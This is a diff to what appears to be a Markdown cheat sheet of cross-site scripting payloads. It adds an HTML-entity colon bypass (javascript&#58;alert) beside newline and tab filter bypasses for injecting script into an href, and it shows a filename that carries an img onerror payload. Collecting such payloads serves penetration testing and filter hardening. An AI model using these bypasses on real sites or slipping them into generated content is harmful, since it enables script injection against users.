@@ -22,9 +22,10 @@ touch "<img src=a onerror=prompt()>.pdf"
 ```
 
 ## Inject into href
-A recent vulnerability that was achieved was due to a bypass with how the payloads were evaluated. Using %0A, %0D and %09 between the javascript and colon allowed the injection of XSS. The code was looking for javascript: but since the payload ended up in the href surrounded by quotes we could do the following:
+A recent vulnerability that was achieved was due to a bypass with how the payloads were evaluated. Using &#58;, %0A, %0D and %09 between the javascript and colon allowed the injection of XSS. The code was looking for javascript: but since the payload ended up in the href surrounded by quotes we could do the following:
 
 ```
+javascript&#58;alert(document.domain);
 javascript%0A:prompt(document.domain)
 javascript%0D:prompt(document.domain)
 javascript%09:prompt(document.domain)
